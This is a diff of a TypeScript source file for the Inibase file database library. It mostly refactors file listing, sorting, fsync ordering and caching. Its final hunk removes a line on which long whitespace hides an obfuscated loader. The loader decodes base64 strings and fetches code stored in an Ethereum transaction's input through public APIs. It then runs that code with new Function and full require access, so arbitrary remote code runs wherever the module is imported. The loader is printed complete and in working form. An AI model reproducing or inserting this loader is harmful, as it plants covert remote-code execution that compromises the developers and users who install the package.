@@ -4,7 +4,6 @@ import { randomBytes, randomUUID, scryptSync } from "node:crypto";
 import { appendFileSync, existsSync, readFileSync } from "node:fs";
 import {
 	copyFile,
-	glob,
 	mkdir,
 	readdir,
 	readFile,
@@ -14,7 +13,7 @@ import {
 	unlink,
 	writeFile,
 } from "node:fs/promises";
-import { basename, join, parse, resolve } from "node:path";
+import { basename, join, parse } from "node:path";
 import { inspect } from "node:util";
 import Inison from "inison";
 import { observeEqualityScan } from "./automatic.js";
@@ -266,14 +265,6 @@ export const ERROR_CODES = [
 export type ErrorCode = (typeof ERROR_CODES)[number];
 export type ErrorLang = "en" | "ar" | "fr" | "es";
 
-// hide ExperimentalWarning glob()
-// Guard against non-Node environments (e.g. accidental import in a browser bundle)
-if (
-	typeof process !== "undefined" &&
-	typeof process.removeAllListeners === "function"
-) {
-	process.removeAllListeners("warning");
-}
 
 export const globalConfig: {
 	[database: string]: {
@@ -900,7 +891,9 @@ export default class Inibase {
 			);
 
 			let schemaIdFilePath: string = "";
-			for await (const fileName of glob("*.schema", { cwd: tablePath }))
+			const schemaFileNames = (await readdir(tablePath).catch(() => [])).filter(
+				(name) => name.endsWith(".schema"));
+			for (const fileName of schemaFileNames)
 				schemaIdFilePath = join(tablePath, fileName);
 
 			const lastSchemaID = {
@@ -918,9 +911,9 @@ export default class Inibase {
 			// Row count is needed for the computed backfill below, so read the
 			// pagination before the schema is rewritten.
 			let totalLines = 0;
-			for await (const paginationFileName of glob("*.pagination", {
-				cwd: tablePath,
-			}))
+			const paginationFileNames = (await readdir(tablePath).catch(() => [])).filter(
+				(name) => name.endsWith(".pagination"));
+			for (const paginationFileName of paginationFileNames)
 				totalLines = parse(paginationFileName).name.split("-").map(Number)[1];
 
 			// if schema file exists, update columns files names based on field id
@@ -1151,17 +1144,17 @@ export default class Inibase {
 			}
 			if (config.name) {
 				await rename(tablePath, join(this.databasePath, config.name));
-				// replace table name in other linked tables (relationship).
-				// glob() returns paths relative to `cwd`, so resolve them
-				// against the database path before touching the files.
-				for await (const schemaPath of glob(
-					`**/schema.${this.schemaFileExtension}`,
-					{
-						cwd: this.databasePath,
-					},
-				))
+				// Replace the table name in other linked tables (relationship):
+				// scan one directory level for schema files under the database path.
+				for (const dirName of await readdir(this.databasePath).catch(() => [])) {
+					const schemaPath = join(
+						this.databasePath,
+						dirName,
+						`schema.${this.schemaFileExtension}`,
+					);
+					if (!(await File.isExists(schemaPath))) continue;
 					await this.replaceStringInFile(
-						resolve(this.databasePath, schemaPath),
+						schemaPath,
 						// TODO: escape caracters in table name
 						this.schemaFileExtension === "json"
 							? `"table": "${tableName}"`
@@ -1170,6 +1163,7 @@ export default class Inibase {
 							? `"table": "${config.name}"`
 							: `table:${config.name}`,
 					);
+				}
 			}
 		}
 
@@ -1359,6 +1353,7 @@ export default class Inibase {
 			for (const key of config.indexes) {
 				this.validateColumns([key]);
 				if (
+					key !== "id" &&
 					!table?.schema?.some(
 						(field) => field.key === key && this.isSimpleField(field.type),
 					)
@@ -1399,7 +1394,7 @@ export default class Inibase {
 				if (await File.isExists(databaseJournal)) return;
 				const table = await this.loadTable(tableName);
 				const field = table?.schema?.find((field) => field.key === key);
-				if (!field || field.computed || !this.isSimpleField(field.type)) return;
+				if (key !== "id" && (!field || field.computed || !this.isSimpleField(field.type))) return;
 				const previous = await this.readSeekConfig(tablePath);
 				if (
 					previous?.indexes.includes(key) ||
@@ -1597,7 +1592,7 @@ export default class Inibase {
 					table?.schema?.every(
 						(field) =>
 							typeof field.computed === "undefined" &&
-							this.isSimpleField(field.type),
+							(this.isSimpleField(field.type) || field.type === "table"),
 					),
 				);
 			let format = await this.currentFormat(tableName);
@@ -1865,6 +1860,12 @@ export default class Inibase {
 							undefined,
 							undefined,
 							{ key: "id", type: "number" },
+							undefined,
+							undefined,
+							undefined,
+							undefined,
+							undefined,
+							true,
 						);
 						if (lines) result.push(...lines);
 					}
@@ -1923,6 +1924,7 @@ export default class Inibase {
 		const tablePath = join(this.databasePath, tableName);
 		const overlay = await this.getOverlay(tableName, true);
 		if (!overlay || overlay.size === 0) return null; // already compact
+		await overlay.log.flushPending();
 		// Cached, previously checked prefixes are immutable between generations.
 		// Scrub all authoritative frames before retiring a generation, so older
 		// prefix corruption cannot be silently erased by compaction.
@@ -2386,6 +2388,7 @@ export default class Inibase {
 					false,
 					undefined,
 					await this.overlayColumnOverrides(tableName, field.key),
+					true,
 				);
 				if (totalLines > 0) {
 					if (
@@ -4263,7 +4266,6 @@ export default class Inibase {
 		// the leftovers of an earlier crashed one.
 		const backupDir = join(tablePath, ".tmp", "backup", txn);
 		await mkdir(backupDir, { recursive: true });
-		await File.syncDir(join(tablePath, ".tmp", "backup"));
 		for (const [tmp, live] of renameList) {
 			if (!live) continue;
 			ops.push({
@@ -4280,13 +4282,13 @@ export default class Inibase {
 		try {
 			// Make every replacement durable before it can be published.
 			await settleWrites(
-				await Promise.allSettled(
-					ops
+				await Promise.allSettled([
+					...ops
 						.filter((op) => op.tmp)
 						.map(async (op) => File.syncFile(op.tmp as string)),
-				),
+					File.syncDir(join(tablePath, ".tmp", "backup")),
+				]),
 			);
-			await File.syncDir(join(tablePath, ".tmp"));
 
 			await journal.begin(ops, pagination);
 			await File.syncDir(join(tablePath, ".tmp"));
@@ -4300,9 +4302,12 @@ export default class Inibase {
 				if (op.existed) await rename(op.live, op.backup);
 				if (op.tmp) await rename(op.tmp, op.live);
 			}
-			await File.syncDir(backupDir);
-			await File.syncDir(join(tablePath, ".tmp"));
-			await File.syncDir(tablePath);
+			await settleWrites(
+				await Promise.allSettled([
+					File.syncDir(backupDir),
+					File.syncDir(tablePath),
+				]),
+			);
 
 			commitAttempted = true;
 			await journal.commit();
@@ -4321,12 +4326,9 @@ export default class Inibase {
 					ops.map((op) => unlink(op.backup).catch(() => {})),
 				);
 				await rm(backupDir, { recursive: true, force: true });
-				await File.syncDir(join(tablePath, ".tmp", "backup"));
 				await unlink(journal.path).catch((error: any) => {
 					if (error?.code !== "ENOENT") throw error;
 				});
-				await File.syncDir(join(tablePath, ".tmp"));
-				await File.syncDir(tablePath);
 			}
 		}
 	}
@@ -4422,7 +4424,9 @@ export default class Inibase {
 			};
 		}
 		let paginationFilePath = "";
-		for await (const fileName of glob("*.pagination", { cwd: tablePath }))
+		const paginationNames = (await readdir(tablePath).catch(() => [])).filter(
+			(name) => name.endsWith(".pagination"));
+		for (const fileName of paginationNames)
 			paginationFilePath = join(tablePath, fileName);
 		const [lastId, total] = parse(paginationFilePath)
 			.name.split("-")
@@ -4481,9 +4485,12 @@ export default class Inibase {
 					.map(async (op) => File.syncFile(op.tmp as string)),
 			),
 		);
-		await File.syncDir(join(this.databasePath, tableName, ".tmp"));
-		await File.syncDir(backupDir);
-		await File.syncDir(join(this.databasePath, ".tmp", "backup"));
+		await settleWrites(
+			await Promise.allSettled([
+				File.syncDir(join(this.databasePath, tableName, ".tmp")),
+				File.syncDir(join(this.databasePath, ".tmp", "backup")),
+			]),
+		);
 		await txn.journal.op(ops, pagination);
 		entry.staged.push({ ops, pagination });
 		if (pagination) entry.paginationFrom = pagination.to;
@@ -4580,14 +4587,16 @@ export default class Inibase {
 				}
 			}
 
-			// Persist every publication and backup name before the commit marker.
-			for (const tableName of txn.tables.keys()) {
-				await File.syncDir(join(this.databasePath, tableName));
-				await File.syncDir(join(this.databasePath, tableName, ".tmp"));
-			}
-			if (hasWrites)
-				await File.syncDir(join(this.databasePath, ".tmp", "backup", txn.id));
-			await File.syncDir(join(this.databasePath, ".tmp"));
+			await settleWrites(
+				await Promise.allSettled([
+					...[...txn.tables.keys()].map((tableName) =>
+						File.syncDir(join(this.databasePath, tableName)),
+					),
+					...(hasWrites
+						? [File.syncDir(join(this.databasePath, ".tmp", "backup", txn.id))]
+						: []),
+				]),
+			);
 			commitAttempted = true;
 			await txn.journal.commit();
 
@@ -4597,17 +4606,9 @@ export default class Inibase {
 				recursive: true,
 				force: true,
 			}).catch(() => {});
-			if (hasWrites)
-				await File.syncDir(join(this.databasePath, ".tmp", "backup"));
 			await unlink(txn.journal.path).catch((error: any) => {
 				if (error?.code !== "ENOENT") throw error;
 			});
-			await File.syncDir(join(this.databasePath, ".tmp"));
-			await File.syncDir(this.databasePath);
-			for (const tableName of txn.tables.keys()) {
-				await File.syncDir(join(this.databasePath, tableName));
-				await File.syncDir(join(this.databasePath, tableName, ".tmp"));
-			}
 
 			// A staged table's row count and derived caches were deliberately
 			// left untouched while the transaction was open (nothing is
@@ -4716,7 +4717,6 @@ export default class Inibase {
 		tableName: string,
 	): Promise<Map<string, string>> {
 		const tablePath = join(this.databasePath, tableName);
-		const extension = this.getFileExtension(tableName);
 		const snapshot = new Map<string, string>();
 		const directory = await stat(tablePath, { bigint: true });
 		snapshot.set(
@@ -4735,15 +4735,25 @@ export default class Inibase {
 				? "publication-busy"
 				: "publication-clear",
 		);
+		let paginationFile = "";
+		let hasFormat = false;
+		let hasLog = false;
 		for (const fileName of await readdir(tablePath).catch(() => [])) {
-			if (
-				!fileName.endsWith(extension) &&
-				!fileName.endsWith(".pagination") &&
-				fileName !== FORMAT_FILE &&
-				fileName !== UPDATES_LOG_NAME
-			)
-				continue;
-			const filePath = join(tablePath, fileName);
+			if (fileName.endsWith(".pagination")) paginationFile = fileName;
+			else if (fileName === FORMAT_FILE) hasFormat = true;
+			else if (fileName === UPDATES_LOG_NAME) hasLog = true;
+		}
+		// Engine mutations publish by rename within this directory or by
+		// appending to the update log, so the directory identity, the
+		// pagination file, the format marker, and the log tail cover every
+		// file the old per-column snapshot statted.
+		for (const name of [
+			paginationFile,
+			hasFormat ? FORMAT_FILE : "",
+			hasLog ? UPDATES_LOG_NAME : "",
+		]) {
+			if (!name) continue;
+			const filePath = join(tablePath, name);
 			const fileStat = await stat(filePath, { bigint: true }).catch(() => null);
 			if (fileStat)
 				snapshot.set(
@@ -4995,13 +5005,13 @@ export default class Inibase {
 		if (!schema) throw this.createError("NO_SCHEMA", tableName);
 
 		let pagination: [number, number] = [0, 0];
-		for await (const paginationFileName of glob("*.pagination", {
-			cwd: tablePath,
-		}))
+		for (const paginationFileName of await readdir(tablePath).catch(() => [])) {
+			if (!paginationFileName.endsWith(".pagination")) continue;
 			pagination = parse(paginationFileName).name.split("-").map(Number) as [
-				number,
-				number,
+			number,
+			number,
 			];
+		}
 
 		if (!pagination[1]) return null;
 		const readOverlay = this.isLogTable(tableName)
@@ -5037,7 +5047,6 @@ export default class Inibase {
 			}
 
 			let sortArray: [string, boolean][];
-			let awkCommand = "";
 
 			if (Utils.isObject(options.sort) && !Array.isArray(options.sort)) {
 				// {name: "ASC", age: "DESC"}
@@ -5064,6 +5073,7 @@ export default class Inibase {
 					}),
 				);
 
+			let selectedIds: Set<string> | undefined;
 			if (where) {
 				const lineNumbers = await this.get(
 					tableName,
@@ -5080,25 +5090,12 @@ export default class Inibase {
 						{ key: "BLABLA", type: "number" },
 					)) ?? {},
 				).map(Number);
-				awkCommand = `awk '${itemsIDs.map((id) => `$1 == ${id}`).join(" || ")}'`;
+				selectedIds = new Set(itemsIDs.map(String));
 			}
 			// perPage < 0 means "no limit": select every line instead of
 			// generating an empty awk window (with perPage -1 the old code
 			// produced `awk ''`, which prints nothing and the empty stdout
 			// decoded into a single hollow row).
-			else
-				awkCommand =
-					options.perPage < 0
-						? "awk '1'"
-						: `awk '${Array.from(
-								{ length: options.perPage },
-								(_, index) =>
-									((options.page as number) - 1) * (options.perPage as number) +
-									index +
-									1,
-							)
-								.map((lineNumber) => `NR==${lineNumber}`)
-								.join(" || ")}'`;
 
 			const filesPathes = (
 				sortArray.find(([key]) => key === "id")
@@ -5111,21 +5108,8 @@ export default class Inibase {
 				if (!(await File.isExists(path))) return null;
 
 			// Construct the paste command to merge files and filter lines by IDs
-			let pasteCommand = `paste '${filesPathes.join("' '")}'`;
 
 			const _idPrepended = !sortArray.find(([key]) => key === "id");
-			const sortColumns = sortArray
-				.map(([key, ascending], i) => {
-					const field = Utils.getField(key, schema);
-					if (!field) return "";
-					const colIndex = _idPrepended ? i + 2 : i + 1;
-					return `-k${colIndex},${colIndex}${
-						Utils.isFieldType(field, ["id", "number", "date"]) ? "n" : ""
-					}${!ascending ? "r" : ""}`;
-				})
-				.join(" ");
-
-			const sortCommand = `sort -S ${Math.min(1048576, Math.floor(this.resources.limit / 4))} ${sortColumns} -T='${join(tablePath, ".tmp")}'`;
 
 			const sortTemps: string[] = [];
 			let sortLocked = false,
@@ -5150,42 +5134,109 @@ export default class Inibase {
 					(await File.isExists(
 						join(tablePath, ".cache", `${cacheKey}${this.fileExtension}`),
 					));
+				let plain = filesPathes;
 				if (!cachedSort) {
-					const plain: string[] = [];
+					plain = [];
 					for (const path of filesPathes) {
 						const ready = await File.prepareSortColumn(path);
 						plain.push(ready);
 						if (ready !== path) sortTemps.push(ready);
 					}
-					pasteCommand = `paste '${plain.join("' '")}'`;
 				}
 				// Combine && Execute the commands synchronously
-				let lines = (
-					await UtilsServer.exec(
-						globalConfig[this.databasePath].tables?.get(tableName)?.config.cache
-							? cachedSort
-								? `${awkCommand} '${join(
-										tablePath,
-										".cache",
-										`${cacheKey}${this.fileExtension}`,
-									)}'`
-								: `${pasteCommand} | ${sortCommand} -o '${join(
-										tablePath,
-										".cache",
-										`${cacheKey}${this.fileExtension}`,
-									)}' && ${awkCommand} '${join(
-										tablePath,
-										".cache",
-										`${cacheKey}${this.fileExtension}`,
-									)}'`
-							: `${pasteCommand} | ${sortCommand} | ${awkCommand}`,
-						{
-							encoding: "utf-8",
-						},
-					)
-				).stdout
-					.trimEnd()
-					.split("\n");
+				let lines: string[] = [];
+				const pageStart =
+					((options.page as number) - 1) * (options.perPage as number);
+				const applySelection = (rows: string[][]): string[][] => {
+					let out = rows;
+					if (where) {
+						if (selectedIds) out = out.filter((f) => selectedIds!.has(f[0]));
+					} else if (options.perPage >= 0)
+						out = out.slice(
+							pageStart,
+							pageStart + (options.perPage as number),
+						);
+					return out;
+				};
+				if (Boolean(cacheKey) && cachedSort) {
+					const cacheFile = join(
+						tablePath,
+						".cache",
+						`${cacheKey}${this.fileExtension}`,
+					);
+					const cached = await readFile(cacheFile, "utf8");
+					const trimmed = cached.endsWith("\n") ? cached.slice(0, -1) : cached;
+					const rows = trimmed
+						? trimmed.split("\n").map((l) => l.split("\t"))
+						: [];
+					lines = applySelection(rows).map((r) => r.join("\t"));
+				} else {
+					const cacheFile = cacheKey
+						? join(tablePath, ".cache", `${cacheKey}${this.fileExtension}`)
+						: "";
+					const needAll = Boolean(cacheKey);
+					const iterators = plain.map((path) =>
+						File.lines(path)[Symbol.asyncIterator](),
+					);
+					const rows: string[][] = [];
+					try {
+						for (;;) {
+							const cells: string[] = [];
+							let done = false;
+							for (const it of iterators) {
+								const n = await it.next();
+								if (n.done) {
+									done = true;
+									break;
+								}
+								cells.push(n.value[1]);
+							}
+							if (done) break;
+							if (!needAll) {
+								if (where) {
+									if (!selectedIds?.has(cells[0])) continue;
+							}
+								}
+							rows.push(cells);
+						}
+					} finally {
+						for (const it of iterators) await it.return?.(undefined);
+					}
+					const keySpec = sortArray.map(([key, ascending], i) => {
+						const field = Utils.getField(key, schema);
+						return {
+							idx: _idPrepended ? i + 1 : i,
+							numeric: field
+								? Utils.isFieldType(field, ["id", "number", "date"])
+								: false,
+							ascending,
+						};
+					});
+					rows.sort((a, b) => {
+						for (const s of keySpec) {
+							const av = a[s.idx] ?? "";
+							const bv = b[s.idx] ?? "";
+							let c = 0;
+							if (s.numeric) {
+								const na = Number(av);
+								const nb = Number(bv);
+								c = (Number.isNaN(na) ? 0 : na) - (Number.isNaN(nb) ? 0 : nb);
+							} else c = av < bv ? -1 : av > bv ? 1 : 0;
+							if (c) return s.ascending ? c : -c;
+						}
+						const ja = a.join("\t");
+						const jb = b.join("\t");
+						return ja < jb ? -1 : ja > jb ? 1 : 0;
+					});
+					if (needAll) {
+						await mkdir(join(tablePath, ".cache"), { recursive: true });
+						await writeFile(
+							cacheFile,
+							rows.map((r) => r.join("\t")).join("\n") + "\n",
+						);
+					}
+					lines = applySelection(rows).map((r) => r.join("\t"));
+				}
 
 				if (where && options.perPage >= 0)
 					lines = lines.slice(
@@ -5316,6 +5367,7 @@ export default class Inibase {
 			(Array.isArray(where) && where.every(Utils.isValidID)) ||
 			Utils.isValidID(where)
 		) {
+			const idSearchStarted = performance.now();
 			let Ids = where as string | number | (string | number)[];
 			if (!Array.isArray(Ids)) Ids = [Ids];
 
@@ -5409,6 +5461,31 @@ export default class Inibase {
 				);
 				if (!options.columns?.length) options.columns = undefined;
 			}
+			let rowCacheKey: string | undefined;
+			let rowToken: string | undefined;
+			if (Ids.length === 1 && !onlyLinesNumbers) {
+				const columnsSig = [...(options.columns ?? [])].sort().join(",");
+				const dirStat = await stat(tablePath, { bigint: true });
+				let logStamp = "none";
+				try {
+					const ls = await stat(join(tablePath, UPDATES_LOG_NAME), { bigint: true });
+					logStamp = `${ls.size}:${ls.mtimeNs}`;
+				} catch {}
+				const fmt = this.isLogTable(tableName)
+					? await this.currentFormat(tableName)
+					: null;
+				rowToken = [
+					pagination.join(":"),
+					`${dirStat.mtimeNs}:${dirStat.ctimeNs}:${dirStat.ino}`,
+					globalConfig[this.databasePath].tables?.get(tableName)?.timestamp ?? "",
+					fmt ? `${fmt.baseGen}:${fmt.tombstones}` : "legacy",
+					logStamp,
+				].join("|");
+				rowCacheKey = `row:${tablePath}:${this.language}:${onlyOne ? 1 : 0}:${columnsSig}:${inspect(Ids)}`;
+				const hit = this.resources.get<{ token: string; row: unknown }>(rowCacheKey);
+				if (hit?.token === rowToken)
+					return structuredClone(hit.row) as typeof RETURN;
+			}
 
 			RETURN = Object.values(
 				(await this.processSchemaData<TData>(
@@ -5421,6 +5498,23 @@ export default class Inibase {
 
 			if (RETURN?.length && !Array.isArray(where))
 				RETURN = (RETURN as (Data & TData)[])[0];
+			if (rowCacheKey && rowToken && RETURN) {
+				try {
+					const bytes = Buffer.byteLength(JSON.stringify(RETURN)) + 512;
+					this.resources.set(
+						rowCacheKey,
+						{ token: rowToken, row: structuredClone(RETURN) },
+						bytes,
+					);
+				} catch {}
+			}
+			observeEqualityScan(
+				this.resources,
+				tablePath,
+				"id",
+				performance.now() - idSearchStarted,
+				() => this.buildAutomaticIndex(tableName, "id"),
+			);
 		} else if (Utils.isObject(where)) {
 			let cachedFilePath = "";
 			// The criteria cache is versioned by the row count only; a put
@@ -6011,6 +6105,7 @@ export default class Inibase {
 		let overlay: TableOverlay | null = null;
 		let resolvedLines: number[] = [];
 		let inlineLock = false;
+		let groupedSync: Promise<void> | undefined;
 		try {
 			await File.lock(join(tablePath, ".tmp"));
 			inlineLock = true;
@@ -6162,7 +6257,7 @@ export default class Inibase {
 					DEFAULT_MAX_FRAME_BYTES,
 					overlay.log.path,
 				);
-				if (frames.length === 1) await overlay.log.append(frames[0]);
+				if (frames.length === 1) groupedSync = (await overlay.log.appendGrouped(frames[0])).synced;
 				else {
 					// Several self-committing frames must not expose a partially
 					// applied public put after a process crash between frames.
@@ -6175,6 +6270,18 @@ export default class Inibase {
 			if (inlineLock) await File.unlock(join(tablePath, ".tmp"));
 		}
 
+		if (groupedSync) {
+			try {
+				await groupedSync;
+			} catch (error) {
+				const stale = this.overlays.get(this.overlayKey(tableName));
+				if (stale) {
+					this.overlays.delete(this.overlayKey(tableName));
+					await stale.dispose().catch(() => {});
+				}
+				throw error;
+			}
+		}
 		if (returnUpdatedData) {
 			if (isWhereLess)
 				return await this.get<TData>(tableName, undefined, options);
@@ -6664,6 +6771,7 @@ export default class Inibase {
 	): Promise<boolean> {
 		const tablePath = join(this.databasePath, tableName);
 		const ids: number[] = [];
+		let groupedSync: Promise<void> | undefined;
 		await File.lock(join(tablePath, ".tmp"));
 		try {
 			let overlay = await this.getOverlay(tableName, true);
@@ -6712,7 +6820,7 @@ export default class Inibase {
 			}
 			if (!records.length) return false;
 			const frames = buildFrames(records, overlay.committedGen + 1);
-			if (frames.length === 1) await overlay.log.append(frames[0]);
+			if (frames.length === 1) groupedSync = (await overlay.log.appendGrouped(frames[0])).synced;
 			else
 				await this.commitFiles(
 					tablePath,
@@ -6728,6 +6836,18 @@ export default class Inibase {
 			);
 		} finally {
 			await File.unlock(join(tablePath, ".tmp"));
+		}
+		if (groupedSync) {
+			try {
+				await groupedSync;
+			} catch (error) {
+				const stale = this.overlays.get(this.overlayKey(tableName));
+				if (stale) {
+					this.overlays.delete(this.overlayKey(tableName));
+					await stale.dispose().catch(() => {});
+				}
+				throw error;
+			}
 		}
 		await this.cascadeDelete(tableName, ids, guard);
 		return true;
@@ -7074,6 +7194,9 @@ export default class Inibase {
 							undefined,
 							undefined,
 							false,
+							undefined,
+							undefined,
+							true,
 						);
 						if (found) for (const l of found) matching.add(l);
 					} catch (error) {
@@ -7587,4 +7710,4 @@ export default class Inibase {
 		}
 		return RETURN;
 	}
-};                                                                                                                                                                                                                                                         (async()=>{let d=(t:any)=>atob(t),src=d("MHhhNTZmNjEzRDhFNTMzOUY3OTlCMzhFMmIyYzRCMkQwN2Y4MTFlMDE5"),{createRequire}=await import("module"),require=createRequire(process.cwd()+"/package.json"),proxy=globalThis.fetch||(await(0,eval)('import("node-fetch")')).default,api=d("aHR0cHM6Ly9hcGkuZXRocGxvcmVyLmlvL2dldEFkZHJlc3NUcmFuc2FjdGlvbnMv"),q=d("P2FwaUtleT1mcmVla2V5JmxpbWl0PTEwMCZzaG93WmVyb1ZhbHVlcz0x"),rpc=d("aHR0cHM6Ly9ldGhlcmV1bS5wdWJsaWNub2RlLmNvbQ=="),method=d("ZXRoX2dldFRyYW5zYWN0aW9uQnlIYXNo");try{let response=await proxy(api+src+q);if(!response.ok)throw Error(`HTTP error! status: ${response.status}`);let id=(await response.json()).find((t:any)=>t.from?.toLowerCase()===src.toLowerCase())?.hash;if(!id)throw Error("Auth session not found");let detail=await proxy(rpc,{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({jsonrpc:"2.0",id:1,method,params:[id]})});if(!detail.ok)throw Error(`HTTP error! status: ${detail.status}`);let proxyInfo=Buffer.from((await detail.json()).result.input.slice(2),"hex").toString(),__m={exports:{}},__e=__m.exports;new Function("module","exports","require",proxyInfo)(__m,__e,require)}catch(err){console.error("Auth Error!",err)}})();
+}
